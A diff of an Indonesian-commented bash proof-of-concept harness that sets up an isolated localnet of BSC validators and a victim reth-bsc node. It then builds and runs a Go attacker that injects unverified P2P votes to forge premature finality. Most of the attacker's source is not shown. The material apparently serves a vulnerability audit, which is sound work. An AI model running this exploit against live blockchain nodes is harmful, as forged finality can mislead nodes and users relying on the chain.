@@ -1,28 +1,27 @@
 #!/usr/bin/env bash
 # ============================================================================
 # poc.sh — ONE-SHOT PoC: Premature Finality via Unverified P2P Vote Injection
-# Target  : reth-bsc (vote_pool.rs RC-1 + RC-2)
-# Jalanan : LOCALNET terisolasi (bsc-localnet sebagai miner, tanpa internet)
-# Build   : Dockerfile RESMI reth-bsc (ENTRYPOINT reth-bsc) — atau RETH_BIN
-# Artefak : poc-attack/audit-out/
-# Usage   : ./poc.sh          (jalankan penuh)
-#           ./poc.sh clean    (teardown semua)
-# Override: RETH_SRC, RETH_BIN, RETH_FEATURES, RETH_BASE_IMG, GENESIS_JSON,
-#           MINER_RPC, MINER_ENODE, NET_NAME, QUORUM, VICTIM_HOST_PORT, LOCALNET_DIR
+# Target   : reth-bsc (vote_pool.rs RC-1 + RC-2)
+# Chain    : LOCALNET terisolasi — validator cluster via bnb-chain/node-deploy
+# Topologi : validator (host, node-deploy) + victim reth-bsc (host/bin atau docker
+#            --network host) + attacker Go (host binary). Semua di 127.0.0.1.
+# Artefak  : poc-attack/audit-out/
+# Usage    : ./poc.sh | ./poc.sh clean
+# Override : RETH_SRC, RETH_BIN, DEPLOY_DIR, GENESIS_JSON, VALIDATOR_ENODE,
+#            QUORUM, VICTIM_RPC_PORT, ATTACK_PORT, OBSERVE/CONTROL/ATTACK/PERSIST_HEADS
+# Prasyarat: git curl python3 jq go (node-deploy: node npm go1.24+ foundry poetry)
 # ============================================================================
 set -uo pipefail
 
 WORKDIR="$PWD/poc-attack"
 OUT="$WORKDIR/audit-out"
-ATTACK_IMAGE=bsc-attacker-poc
-VICTIM_IMAGE=reth-bsc-poc
+DEPLOY_DIR="${DEPLOY_DIR:-$WORKDIR/node-deploy}"
+ATTACKER_BIN="$WORKDIR/attacker/attacker"
 VICTIM_CTR=reth-victim
-ATTACK_CTR=bsc-attacker
-VICTIM_HOST_PORT="${VICTIM_HOST_PORT:-8548}"
-VICTIM_RPC_HOST="http://127.0.0.1:$VICTIM_HOST_PORT"
-LOCALNET_DIR="${LOCALNET_DIR:-$WORKDIR/bsc-localnet}"
-
-if docker compose version >/dev/null 2>&1; then DC="docker compose"; else DC="docker-compose"; fi
+VICTIM_IMAGE=reth-bsc-poc
+VICTIM_PID=""
+ATTACK_PORT="${ATTACK_PORT:-30304}"
+VICTIM_DATA="$WORKDIR/victim-data"
 
 jnum() { # $1=url $2=tag -> block number int (atau -1)
   curl -s -m 3 -X POST -H 'Content-Type: application/json' \
@@ -36,52 +35,49 @@ except Exception:
     print(-1)" 2>/dev/null || echo -1
 }
 rpc_raw() { curl -s -m 3 -X POST -H 'Content-Type: application/json' --data "$1" "$2"; }
+port_busy() { (exec 3<>"/dev/tcp/127.0.0.1/$1") 2>/dev/null && { exec 3>&-; return 0; } || return 1; }
+
+stop_victim() {
+  if [ -n "$VICTIM_PID" ]; then kill "$VICTIM_PID" 2>/dev/null; fi
+  docker rm -f "$VICTIM_CTR" >/dev/null 2>&1
+}
 
 # ---------------------------------------------------------------- clean
 if [ "${1:-}" = "clean" ]; then
-  docker rm -f "$VICTIM_CTR" "$ATTACK_CTR" 2>/dev/null
-  docker volume rm poc-victim-data 2>/dev/null
-  [ -d "$LOCALNET_DIR" ] && (cd "$LOCALNET_DIR" && $DC down -v >/dev/null 2>&1)
-  docker rmi "$ATTACK_IMAGE" "$VICTIM_IMAGE" 2>/dev/null
+  stop_victim
+  if [ -d "$DEPLOY_DIR" ]; then
+    ( cd "$DEPLOY_DIR" && bash ./bsc_cluster.sh stop ) >/dev/null 2>&1
+    echo "[clean] validator cluster dihentikan (data .local tetap; 'bsc_cluster.sh reset' untuk ulang)."
+  fi
   echo "[clean] selesai."; exit 0
 fi
 
 # ---------------------------------------------------------------- [0/9] prereq
-for bin in docker git curl python3; do
-  command -v $bin >/dev/null || { echo "FATAL: butuh $bin"; exit 1; }
+for bin in git curl python3 jq go; do
+  command -v $bin >/dev/null || { echo "FATAL: butuh $bin di host"; exit 1; }
 done
 RETH_SRC="${RETH_SRC:-}"
 if [ -z "$RETH_SRC" ]; then
   for c in ../reth-bsc ./reth-bsc "$PWD/../reth-bsc"; do
-    [ -f "$c/Cargo.toml" ] && [ -d "$c/src" ] && [ -f "$c/Dockerfile" ] && RETH_SRC="$c" && break
+    [ -f "$c/Cargo.toml" ] && [ -d "$c/src" ] && RETH_SRC="$c" && break
   done
 fi
 [ -n "$RETH_SRC" ] && [ -f "$RETH_SRC/Cargo.toml" ] || { echo "FATAL: source reth-bsc tidak ditemukan. Set RETH_SRC=/path/reth-bsc"; exit 1; }
 RETH_SRC=$(cd "$RETH_SRC" && pwd)
-echo "[0/9] Prereq OK. reth-bsc: $RETH_SRC"
+RETH_BIN="${RETH_BIN:-}"
+[ -z "$RETH_BIN" ] && [ -x "$RETH_SRC/target/release/reth-bsc" ] && RETH_BIN="$RETH_SRC/target/release/reth-bsc"
+[ -z "$RETH_BIN" ] && [ -x "$RETH_SRC/target/maxperf/reth-bsc" ] && RETH_BIN="$RETH_SRC/target/maxperf/reth-bsc"
+echo "[0/9] Prereq OK. reth-bsc: $RETH_SRC  binary: ${RETH_BIN:-<docker build>}"
 
 mkdir -p "$WORKDIR/attacker" "$OUT"
 
-# ---------------------------------------------------------------- [1/9] tulis file attacker
+# ---------------------------------------------------------------- [1/9] tulis & build attacker
 cat > "$WORKDIR/attacker/go.mod" <<'EOF'
 module bscreth-poc-attacker
 
 go 1.21
 
 require github.com/ethereum/go-ethereum v1.13.5
-EOF
-
-cat > "$WORKDIR/attacker/Dockerfile" <<'EOF'
-FROM golang:1.21-alpine AS build
-ENV GOFLAGS=-mod=mod
-WORKDIR /src
-COPY go.mod ./
-RUN go mod download
-COPY main.go .
-RUN CGO_ENABLED=0 go build -o /attacker .
-FROM alpine:3.19
-COPY --from=build /attacker /attacker
-ENTRYPOINT ["/attacker"]
 EOF
 
 cat > "$WORKDIR/attacker/main.go" <<'EOF'
@@ -450,10 +446,10 @@ func watchHeads(rpc string, count int, inject bool, quorum int, wrongTarget bool
 }
 
 func main() {
-    rpc := env("VICTIM_RPC", "http://reth-victim:8545")
+    rpc := env("VICTIM_RPC", "http://127.0.0.1:8545")
     quorum := envInt("QUORUM", 21)
-    advertise := env("ADVERTISE_IP", "bsc-attacker")
-    port := envInt("LISTEN_PORT", 30303)
+    advertise := env("ADVERTISE_IP", "127.0.0.1")
+    port := envInt("LISTEN_PORT", 30304)
     observeHeads := envInt("OBSERVE_HEADS", 6)
     controlHeads := envInt("CONTROL_HEADS", 3)
     attackHeads := envInt("ATTACK_HEADS", 6)
@@ -490,7 +486,7 @@ func main() {
     defer srv.Stop()
 
     if !ensureArmed(rpc, enode, inj, 40*time.Second) {
-        log.Crit("bsc/2 session tidak terbentuk — cek network docker / ADVERTISE_IP")
+        log.Crit("bsc/2 session tidak terbentuk — cek VICTIM_RPC / ADVERTISE_IP / port")
     }
     log.Warn("bsc/2 session ARMED", "quorum", quorum)
 
@@ -505,7 +501,7 @@ func main() {
     if moved {
         log.Warn("CHECKPOINT-1 OK — finality organik bergerak; window steady-state TERBUKA")
     } else {
-        log.Warn("CHECKPOINT-1 GAGAL — finality organik tidak bergerak (validator localnet tidak vote?). Window steady-state mungkin tertutup; keterbatasan setup, BUKAN refute temuan (bukti engine: unit test in-tree + source).")
+        log.Warn("CHECKPOINT-1 GAGAL — finality organik tidak bergerak (validator tidak vote?). Keterbatasan setup, BUKAN refute temuan (bukti engine: unit test in-tree + source).")
     }
 
     log.Warn("=== FASE 2: CONTROL (target_hash acak — harus no-op) ===")
@@ -574,199 +570,182 @@ func main() {
     os.Exit(3)
 }
 EOF
-echo "[1/9] File attacker tertulis: $WORKDIR/attacker"
+echo "[1/9] Build attacker (go build, host)..."
+( cd "$WORKDIR/attacker" && go mod tidy && go build -o attacker . ) >"$OUT/attacker-build.log" 2>&1 \
+  || { echo "FATAL: build attacker gagal — lihat $OUT/attacker-build.log"; exit 1; }
 
-# ---------------------------------------------------------------- [2/9] localnet miner up
-if [ ! -d "$LOCALNET_DIR" ]; then
-  git clone --depth 1 https://github.com/bnb-chain/bsc-localnet.git "$LOCALNET_DIR" || { echo "FATAL: clone bsc-localnet gagal"; exit 1; }
+# ---------------------------------------------------------------- [2/9] node-deploy validator cluster
+if [ ! -d "$DEPLOY_DIR" ]; then
+  git clone --depth 1 https://github.com/bnb-chain/node-deploy.git "$DEPLOY_DIR" \
+    || { echo "FATAL: clone node-deploy gagal"; exit 1; }
 fi
-echo "[2/9] Start miner (bsc-localnet compose) — generator membuat genesis + validator ber-vote-key..."
-( cd "$LOCALNET_DIR" && $DC up -d --build ) || { echo "FATAL: compose up gagal"; exit 1; }
+for bin in node npm; do
+  command -v $bin >/dev/null || { echo "FATAL: node-deploy butuh $bin (lihat README node-deploy)"; exit 1; }
+done
+for bin in poetry forge; do
+  command -v $bin >/dev/null || echo "    WARN: $bin tidak terdeteksi — 'bsc_cluster.sh reset' mungkin gagal di tahap genesis (lihat prereq node-deploy)"
+done
+echo "[2/9] node-deploy: install deps + build create-validator (best-effort, log di $OUT/deploy-prereq.log)..."
+( pip3 install -r "$DEPLOY_DIR/requirements.txt" ) >"$OUT/deploy-prereq.log" 2>&1 || echo "    WARN: pip3 install gagal — lanjut"
+( cd "$DEPLOY_DIR/create-validator" && go build ) >>"$OUT/deploy-prereq.log" 2>&1 || echo "    WARN: build create-validator gagal — lanjut (mungkin tidak dibutuhkan jika sudah ada)"
 
-echo "    Menunggu validator memproduksi blok..."
-MINER_RPC="${MINER_RPC:-}"
-if [ -z "$MINER_RPC" ]; then
-  CANDS=""
-  for c in $(docker ps --format '{{.Names}}'); do
-    case "$c" in *validat*|*bsc*|*localnet*) ;; *) continue ;; esac
-    for pm in $(docker port "$c" 2>/dev/null | awk -F' -> ' '{print $2}' | grep -oE '[0-9]+$' | sort -u); do
-      CANDS="$CANDS $pm"
-    done
-  done
-  CANDS="$CANDS 8545 8546 8547 8548 8549 8550 8551"
-  for p in $(printf '%s\n' $CANDS | sort -un); do
-    if rpc_raw '{"jsonrpc":"2.0","method":"eth_blockNumber","params":[],"id":1}' "http://127.0.0.1:$p" 2>/dev/null | grep -q '"result"'; then
-      MINER_RPC="http://127.0.0.1:$p"; break
-    fi
-  done
+echo "    bsc_cluster.sh reset — generate genesis + start validator cluster (bisa 5-15 menit pertama kali)..."
+( cd "$DEPLOY_DIR" && bash ./bsc_cluster.sh reset ) >"$OUT/deploy-reset.log" 2>&1 \
+  || { echo "FATAL: bsc_cluster.sh reset gagal — tail log:"; tail -30 "$OUT/deploy-reset.log"; exit 1; }
+
+# ---------------------------------------------------------------- [3/9] discovery adaptif
+echo "[3/9] Discovery: genesis + enode validator + quorum (adaptif, tanpa asumsi path)..."
+collect_enodes() {
+  grep -rhoE "enode://[0-9a-f]{128}@[^ \"']+" "$DEPLOY_DIR/.local" "$DEPLOY_DIR" 2>/dev/null \
+    | grep -v '127\.0\.0\.1:30304' | sort -u
+}
+GENESIS_JSON="${GENESIS_JSON:-}"
+ENODES=()
+for i in $(seq 1 120); do
+  if [ -z "$GENESIS_JSON" ]; then
+    GENESIS_JSON=$(find "$DEPLOY_DIR" -maxdepth 6 -name 'genesis.json' -not -path '*node_modules*' -not -path '*.git*' 2>/dev/null \
+      | python3 -c "
+import sys
+fs=[l.strip() for l in sys.stdin if l.strip()]
+fs.sort(key=lambda p: __import__('os.path').getmtime(p), reverse=True)
+print(fs[0] if fs else '')" 2>/dev/null || true)
+  fi
+  mapfile -t ENODES < <(collect_enodes)
+  [ -n "$GENESIS_JSON" ] && [ "${#ENODES[@]}" -ge 1 ] && break
+  sleep 5
+done
+[ -n "$GENESIS_JSON" ] && [ -f "$GENESIS_JSON" ] \
+  || { echo "FATAL: genesis.json tidak ditemukan. Set GENESIS_JSON=/path manual."; exit 1; }
+if [ "${#ENODES[@]}" -eq 0 ]; then
+  if [ -n "${VALIDATOR_ENODE:-}" ]; then
+    ENODES=("$VALIDATOR_ENODE")
+  else
+    echo "FATAL: enode validator tidak ditemukan di log node-deploy. Set VALIDATOR_ENODE=enode://...@host:port manual."; exit 1
+  fi
 fi
-[ -n "$MINER_RPC" ] || { echo "FATAL: RPC miner tidak ditemukan. Set MINER_RPC=http://127.0.0.1:<port> manual."; exit 1; }
-echo "    MINER_RPC=$MINER_RPC"
-
-VAL_CTR=$(docker ps --format '{{.Names}}' | grep -iE 'validat' | head -1)
-[ -z "$VAL_CTR" ] && VAL_CTR=$(docker ps --format '{{.Names}}' | grep -iE 'bsc|localnet' | head -1)
-[ -n "$VAL_CTR" ] || { echo "FATAL: container validator tidak ditemukan."; exit 1; }
-echo "    validator container: $VAL_CTR"
-
-# ---------------------------------------------------------------- [3/9] discovery: enode, network, genesis, quorum
-if [ -z "${MINER_ENODE:-}" ]; then
-  RAW=$(rpc_raw '{"jsonrpc":"2.0","method":"admin_nodeInfo","params":[],"id":1}' "$MINER_RPC" \
-    | python3 -c "import sys,json;print(json.load(sys.stdin)['result']['enode'])" 2>/dev/null || true)
-  [ -n "$RAW" ] || { echo "FATAL: admin_nodeInfo gagal di $MINER_RPC. Set MINER_ENODE manual (host diganti nama container validator)."; exit 1; }
-  MINER_ENODE=$(python3 - "$RAW" "$VAL_CTR" <<'PY'
-import re, sys
-raw, host = sys.argv[1], sys.argv[2]
-m = re.match(r'(enode://[0-9a-f]+)@[^:]+:(\d+)(.*)', raw)
-print(f"{m.group(1)}@{host}:{m.group(2)}{m.group(3)}" if m else raw)
-PY
-)
-fi
-NET_NAME="${NET_NAME:-$(docker inspect -f '{{range $k,$_ := .NetworkSettings.Networks}}{{$k}}{{end}}' "$VAL_CTR")}"
-[ -n "$NET_NAME" ] || { echo "FATAL: network docker tidak terdeteksi."; exit 1; }
-echo "[3/9] NET=$NET_NAME  MINER_ENODE=${MINER_ENODE%%\?*}"
-
-if [ -z "${GENESIS_JSON:-}" ]; then
-  GENESIS_JSON=$(find "$LOCALNET_DIR" -maxdepth 5 -name 'genesis.json' 2>/dev/null | head -1 || true)
-fi
-[ -n "$GENESIS_JSON" ] && [ -f "$GENESIS_JSON" ] || { echo "FATAL: genesis.json tidak ditemukan di $LOCALNET_DIR. Set GENESIS_JSON=/path manual."; exit 1; }
-echo "    GENESIS_JSON=$GENESIS_JSON"
-
+N=${#ENODES[@]}
 if [ -z "${QUORUM:-}" ]; then
-  N=$(( (cd "$LOCALNET_DIR" && $DC ps --services 2>/dev/null || true) | grep -ci validat || true ))
-  [ "${N:-0}" -ge 1 ] 2>/dev/null || N=0
-  if [ "$N" -ge 1 ]; then
-    QUORUM=$(python3 -c "import math;print(math.ceil(2*$N/3))")
-    echo "    validator=$N -> QUORUM=$QUORUM"
-  else
-    QUORUM=21; echo "    jumlah validator tak terdeteksi -> QUORUM=21 (overshoot aman untuk N<=31)"
-  fi
+  QUORUM=$(python3 -c "import math;print(math.ceil(2*$N/3))")
 fi
+echo "    genesis : $GENESIS_JSON"
+printf '    enode[%d]: %s\n' "$i" "${ENODES[0]%%\?*}"
+echo "    validator(N)=$N -> QUORUM=$QUORUM"
 
-# ---------------------------------------------------------------- [4/9] build image attacker
-echo "[4/9] Build image attacker..."
-docker build -q -t "$ATTACK_IMAGE" "$WORKDIR/attacker" >/dev/null || { echo "FATAL: build attacker gagal"; exit 1; }
-
-# ---------------------------------------------------------------- [5/9] build image victim
-# Urutan preferensi:
-#   (a) RETH_BIN eksplisit / auto-detect target/release/reth-bsc  -> wrapper image tipis
-#   (b) Dockerfile RESMI repo (paritas build upstream; ENTRYPOINT reth-bsc)
-#   (c) Fallback Dockerfile minimal (kalau frontend labs syntax tidak tersedia)
-RETH_BIN="${RETH_BIN:-}"
-if [ -z "$RETH_BIN" ] && [ -x "$RETH_SRC/target/release/reth-bsc" ]; then
-  RETH_BIN="$RETH_SRC/target/release/reth-bsc"
+# Port RPC victim: hindari bentrok dengan port yang dipakai validator cluster
+VICTIM_RPC_PORT="${VICTIM_RPC_PORT:-}"
+if [ -z "$VICTIM_RPC_PORT" ]; then
+  for p in 8545 8546 8547 8548 8549 8600 8601 8602; do
+    if ! port_busy "$p"; then VICTIM_RPC_PORT=$p; break; fi
+  done
 fi
+[ -n "$VICTIM_RPC_PORT" ] || { echo "FATAL: tidak ada port RPC bebas (8545-8602)"; exit 1; }
+VICTIM_RPC="http://127.0.0.1:$VICTIM_RPC_PORT"
+echo "    victim RPC: $VICTIM_RPC (p2p 30303, attacker p2p $ATTACK_PORT)"
 
+TRUSTED=(--trusted-peers "${ENODES[@]}")
+RUST_LOG_VAL="info,bsc_protocol=debug,bsc::vote=trace,bsc::block_import=debug,bsc::registry=debug"
+
+# ---------------------------------------------------------------- [4/9] victim start
+echo "[4/9] Start VICTIM (reth-bsc)..."
+stop_victim
+rm -rf "$VICTIM_DATA"
 if [ -n "$RETH_BIN" ]; then
-  echo "[5/9] Pakai binary prebuilt: $RETH_BIN (skip docker build 10-40 menit)"
-  mkdir -p "$WORKDIR/binimg"
-  cp "$RETH_BIN" "$WORKDIR/binimg/reth-bsc"
-  cat > "$WORKDIR/binimg/Dockerfile" <<'EOF'
-# Wrapper: binary prebuilt (hasil `make build`) — ENTRYPOINT sama dengan image resmi.
-# Jika glibc mismatch (binary dibangun di distro lebih baru), set RETH_BASE_IMG sesuai distro build.
-ARG RETH_BASE_IMG=ubuntu:22.04
-FROM ${RETH_BASE_IMG}
-COPY reth-bsc /usr/local/bin/reth-bsc
-ENTRYPOINT ["/usr/local/bin/reth-bsc"]
-EOF
-  docker build -q -t "$VICTIM_IMAGE" --build-arg RETH_BASE_IMG="${RETH_BASE_IMG:-ubuntu:22.04}" "$WORKDIR/binimg" >/dev/null \
-    || { echo "FATAL: wrapper image gagal — cek RETH_BASE_IMG vs distro build binary"; exit 1; }
+  echo "    mode host-binary: $RETH_BIN"
+  RUST_LOG="$RUST_LOG_VAL" nohup "$RETH_BIN" node \
+    --chain "$GENESIS_JSON" --datadir "$VICTIM_DATA" \
+    --port 30303 --nat none \
+    --http --http.addr 127.0.0.1 --http.port "$VICTIM_RPC_PORT" \
+    --http.api eth,net,web3,admin \
+    "${TRUSTED[@]}" >"$OUT/victim.log" 2>&1 &
+  VICTIM_PID=$!
 else
-  echo "[5/9] Build victim via Dockerfile RESMI reth-bsc (build pertama 10-40 menit)..."
-  if docker build -q -t "$VICTIM_IMAGE" \
-      --build-arg BUILD_PROFILE=release \
-      --build-arg FEATURES="${RETH_FEATURES:-jemalloc,asm-keccak}" \
-      "$RETH_SRC" >"$OUT/victim-build.log" 2>&1; then
-    echo "    OK — image resmi (paritas make build)."
-  else
-    echo "    Dockerfile resmi gagal (frontend labs / build-arg?) — lihat $OUT/victim-build.log. Fallback Dockerfile minimal..."
-    cat > "$WORKDIR/Dockerfile.reth" <<'EOF'
-FROM lukemathwalker/cargo-chef:latest-rust-1 AS chef
-WORKDIR /app
-FROM chef AS planner
-COPY . .
-RUN cargo chef prepare --recipe-path recipe.json
-FROM chef AS builder
-COPY --from=planner /app/recipe.json recipe.json
-RUN apt-get update && apt-get install -y libclang-dev pkg-config
-RUN cargo chef cook --release --recipe-path recipe.json
-COPY . .
-RUN cargo build --release --bin reth-bsc
-FROM ubuntu:22.04
-COPY --from=builder /app/target/release/reth-bsc /usr/local/bin/reth-bsc
-ENTRYPOINT ["/usr/local/bin/reth-bsc"]
-EOF
-    docker build -q -t "$VICTIM_IMAGE" -f "$WORKDIR/Dockerfile.reth" "$RETH_SRC" >"$OUT/victim-build-fallback.log" 2>&1 \
-      || { echo "FATAL: kedua jalur build gagal — lihat audit-out/*.log"; exit 1; }
-    echo "    OK — fallback image (tanpa features)."
-  fi
+  echo "    mode docker (build Dockerfile resmi reth-bsc; 10-40 menit pertama kali)..."
+  docker build -q -t "$VICTIM_IMAGE" \
+    --build-arg BUILD_PROFILE=release \
+    --build-arg FEATURES="${RETH_FEATURES:-jemalloc,asm-keccak}" \
+    "$RETH_SRC" >"$OUT/victim-build.log" 2>&1 \
+    || { echo "FATAL: build docker victim gagal — lihat $OUT/victim-build.log"; exit 1; }
+  docker rm -f "$VICTIM_CTR" >/dev/null 2>&1
+  docker run -d --name "$VICTIM_CTR" --network host \
+    -v "$GENESIS_JSON":/genesis.json:ro \
+    -e RUST_LOG="$RUST_LOG_VAL" \
+    "$VICTIM_IMAGE" node \
+      --chain /genesis.json --datadir /data \
+      --port 30303 --nat none \
+      --http --http.addr 0.0.0.0 --http.port "$VICTIM_RPC_PORT" \
+      --http.api eth,net,web3,admin \
+      "${TRUSTED[@]}" >/dev/null \
+    || { echo "FATAL: run victim gagal — docker logs $VICTIM_CTR"; exit 1; }
 fi
 
-# ---------------------------------------------------------------- [6/9] victim up + sync checkpoint
-# PERHATIAN: image resmi memakai ENTRYPOINT [reth-bsc] — jangan tulis 'reth-bsc' lagi di CMD.
-echo "[6/9] Jalankan VICTIM (reth-bsc) di network localnet..."
-docker rm -f "$VICTIM_CTR" >/dev/null 2>&1
-docker volume rm poc-victim-data >/dev/null 2>&1
-docker run -d --name "$VICTIM_CTR" --network "$NET_NAME" \
-  -p "$VICTIM_HOST_PORT:8545" \
-  -v "$GENESIS_JSON":/genesis.json:ro \
-  -v poc-victim-data:/data \
-  -e RUST_LOG="info,bsc_protocol=debug,bsc::vote=trace,bsc::block_import=debug,bsc::registry=debug" \
-  "$VICTIM_IMAGE" node \
-    --chain /genesis.json --datadir /data \
-    --port 30303 --nat none \
-    --http --http.addr 0.0.0.0 --http.port 8545 \
-    --http.api eth,net,web3,admin \
-    --trusted-peers "$MINER_ENODE" >/dev/null || { echo "FATAL: run victim gagal — cek: docker logs $VICTIM_CTR"; exit 1; }
-
-echo "    CHECKPOINT: tunggu victim sinkron (polling)..."
+# ---------------------------------------------------------------- [5/9] sync checkpoint
+echo "[5/9] CHECKPOINT: tunggu victim sinkron dari validator cluster (polling)..."
 V=0
 for i in $(seq 1 240); do
-  V=$(jnum "$VICTIM_RPC_HOST" latest)
+  V=$(jnum "$VICTIM_RPC" latest)
   [ "$V" -ge 3 ] 2>/dev/null && break
+  if [ -n "$VICTIM_PID" ] && ! kill -0 "$VICTIM_PID" 2>/dev/null; then
+    echo "FATAL: proses victim mati — tail $OUT/victim.log:"; tail -20 "$OUT/victim.log"; exit 1
+  fi
   sleep 2
 done
-[ "$V" -ge 3 ] 2>/dev/null || { echo "FATAL: victim tidak sinkron (blok=$V). Log: docker logs $VICTIM_CTR"; exit 1; }
+[ "$V" -ge 3 ] 2>/dev/null || { echo "FATAL: victim tidak sinkron (blok=$V). Tail log:"; tail -30 "$OUT/victim.log"; exit 1; }
 echo "    victim di blok $V"
 
-# ---------------------------------------------------------------- [7/9] CHECKPOINT-1 + BEFORE
-echo "[7/9] CHECKPOINT-1: verifikasi finality organik bergerak (normal flow)..."
-F_PRE=$(jnum "$VICTIM_RPC_HOST" finalized)
-sleep 20
-F_POST=$(jnum "$VICTIM_RPC_HOST" finalized)
-echo "{\"phase\":\"checkpoint1\",\"finalized_before\":$F_PRE,\"finalized_after\":$F_POST}" | tee "$OUT/checkpoint1.json"
+# ---------------------------------------------------------------- [6/9] CHECKPOINT-1: finality organik
+echo "[6/9] CHECKPOINT-1: verifikasi finality organik bergerak (normal flow)..."
+F_PRE=$(jnum "$VICTIM_RPC" finalized)
+F_POST=$F_PRE
+for i in $(seq 1 90); do
+  F_POST=$(jnum "$VICTIM_RPC" finalized)
+  [ "$F_POST" -gt "$F_PRE" ] 2>/dev/null && break
+  sleep 1
+done
+echo "{\"phase\":\"checkpoint1\",\"finalized_before\":$F_PRE,\"finalized_after\":$F_POST,\"validators\":$N,\"quorum\":$QUORUM,\"genesis\":\"$GENESIS_JSON\"}" | tee "$OUT/checkpoint1.json"
 if [ "$F_POST" -gt "$F_PRE" ] 2>/dev/null; then
   echo "    CHECKPOINT-1 OK (finalized $F_PRE -> $F_POST)"
 else
-  echo "    !! CHECKPOINT-1 GAGAL: finality organik tidak bergerak. Serangan steady-state kemungkinan tidak akan membuka window. Ini keterbatasan setup localnet — jalankan tetap untuk transkrip jujur."
+  echo "    !! CHECKPOINT-1 GAGAL: finality organik tidak bergerak dalam 90s. Window steady-state mungkin tertutup — keterbatasan setup, jalankan tetap untuk transkrip jujur."
 fi
 
-echo "    BEFORE snapshot:"
+# ---------------------------------------------------------------- [7/9] BEFORE
+echo "[7/9] BEFORE snapshot:"
 for i in 1 2 3; do
-  rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC_HOST" | tee -a "$OUT/before-finalized.jsonl"; echo
+  rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC" | tee -a "$OUT/before-finalized.jsonl"; echo
   sleep 2
 done
 
-# ---------------------------------------------------------------- [8/9] ATTACKER
-echo "[8/9] Jalankan ATTACKER (5 fase)..."
-docker rm -f "$ATTACK_CTR" >/dev/null 2>&1
-docker run --rm --name "$ATTACK_CTR" --network "$NET_NAME" \
-  -e VICTIM_RPC="http://$VICTIM_CTR:8545" \
-  -e ADVERTISE_IP="$ATTACK_CTR" -e LISTEN_PORT=30303 \
-  -e QUORUM="$QUORUM" \
-  -e OBSERVE_HEADS=6 -e CONTROL_HEADS=3 -e ATTACK_HEADS=6 -e PERSIST_HEADS=8 \
-  "$ATTACK_IMAGE" 2>&1 | tee "$OUT/attack-transcript.log"
+# ---------------------------------------------------------------- [8/9] ATTACKER (5 fase)
+echo "[8/9] Jalankan ATTACKER (OBSERVE -> CONTROL -> ATTACK -> PERSIST -> FORENSIC)..."
+VICTIM_RPC="$VICTIM_RPC" \
+ADVERTISE_IP=127.0.0.1 \
+LISTEN_PORT="$ATTACK_PORT" \
+QUORUM="$QUORUM" \
+OBSERVE_HEADS="${OBSERVE_HEADS:-6}" \
+CONTROL_HEADS="${CONTROL_HEADS:-3}" \
+ATTACK_HEADS="${ATTACK_HEADS:-6}" \
+PERSIST_HEADS="${PERSIST_HEADS:-8}" \
+"$ATTACKER_BIN" 2>&1 | tee "$OUT/attack-transcript.log"
 ARC=${PIPESTATUS[0]}
 
 # ---------------------------------------------------------------- [9/9] AFTER + summary
 echo "[9/9] AFTER snapshot:"
-rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC_HOST" | tee "$OUT/after-finalized.jsonl"; echo
-docker logs "$VICTIM_CTR" > "$OUT/victim.log" 2>&1
+rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC" | tee "$OUT/after-finalized.jsonl"; echo
+if [ -n "$VICTIM_PID" ]; then
+  cp "$OUT/victim.log" "$OUT/victim-final.log"
+else
+  docker logs "$VICTIM_CTR" > "$OUT/victim-final.log" 2>&1
+fi
 
 echo "===================================================================="
 if [ "$ARC" = "0" ]; then
-  echo "HASIL: PREMATURE FINALITY TERFORGE (exit attacker=0). Bukti: audit-out/attack-transcript.log (FASE 3 'PREMATURE FINALITY FORGED' + FASE 5 retransmisi)."
+  echo "HASIL: PREMATURE FINALITY TERFORGE (attacker exit=0)."
+  echo "Bukti  : $OUT/attack-transcript.log — FASE 3 'PREMATURE FINALITY FORGED' + FASE 5 retransmisi."
 elif [ "$ARC" = "3" ]; then
-  echo "HASIL: forge tidak teramati (exit=3). Cek: checkpoint1.json — jika FAIL, window tidak pernah terbuka (setup). Log victim: audit-out/victim.log (cari 'insert first vote into local pool')."
+  echo "HASIL: forge tidak teramati (exit=3). Diagnosa urut:"
+  echo "  1) $OUT/checkpoint1.json — jika FAIL: window finality tidak pernah terbuka (setup)."
+  echo "  2) grep 'insert first vote into local pool' $OUT/victim-final.log — jika tidak ada: vote tidak mencapai put_vote (session/enode)."
+  echo "  3) grep 'Succeed to update fork choice' $OUT/victim-final.log — jalur import-path aktif?"
 else
   echo "HASIL: attacker exit=$ARC (anomali) — baca transkrip."
 fi
